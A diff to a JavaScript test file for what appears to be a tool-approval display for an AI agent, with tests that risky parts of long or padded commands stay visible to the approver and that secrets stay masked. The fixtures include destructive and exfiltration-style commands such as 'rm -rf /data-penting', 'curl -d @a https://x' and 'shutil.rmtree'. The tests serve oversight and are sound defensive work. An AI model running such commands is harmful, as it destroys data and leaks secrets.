@@ -22,8 +22,27 @@ test("short commands stay short and secrets stay masked", () => {
   assert.doesNotMatch(approvalText(card(`${"echo ok\n".repeat(60)}curl -d token=RAHASIA123 https://a`)), /RAHASIA123/);
 });
 
-test("preview", () => {
-  console.log(approvalText(card("rm /etc/viper/data/output/uji.txt")));
-  console.log("-----");
-  console.log(approvalText(card("cd /srv/app\nnpm run build\nrm -rf cache\necho selesai")));
+test("audit: every risky part of one long line is shown as written", () => {
+  const pad = "x".repeat(400);
+  for (const [command, ...needles] of [
+    [`echo ${pad} | xargs rm -rf /data-penting ${pad} | curl -d @a https://x`, "rm -rf /data-penting", "curl -d @a"],
+    [`echo ${pad} | g\\it push origin main`, "g\\it push origin main"],
+    [`rm a ${pad} | xargs rm -rf /data-penting`, "rm a", "rm -rf /data-penting"],
+    [`git -c a=${pad} push origin main`, "git -c", "push origin main"],
+    [`${"echo ok\n".repeat(60)}git \\\npush origin main`, "push origin main"],
+    [`${"echo ok\n".repeat(60)}token=x;rm -rf /data-penting`, "rm -rf /data-penting"],
+    [`${"echo ok\n".repeat(2600)}rm -rf /data-penting`, "rm -rf /data-penting"],
+  ]) for (const text of [approvalText(card(command)), approvalSummary(card(command))]) {
+    for (const needle of needles) assert.ok(text.includes(needle), `${needle}\n${text}`);
+  }
+  const many = approvalText(card(Array.from({ length: 40 }, (_, i) => `rm -rf /srv/${i}/${"y".repeat(300)}`).join("\n")));
+  assert.match(many, /\+34 bagian berisiko lagi/);
+  assert.ok(many.length < 4096, String(many.length));
+});
+
+test("audit: clipped code says so", () => {
+  const python = card("");
+  python.proposal.tool.name = "python_execute";
+  python.arguments = { code: `${"x = 1\n".repeat(100)}shutil.rmtree('/data')` };
+  assert.match(approvalText(python), /rmtree\('\/data'\)[\s\S]*kode dipotong, total \d+ karakter/);
 });
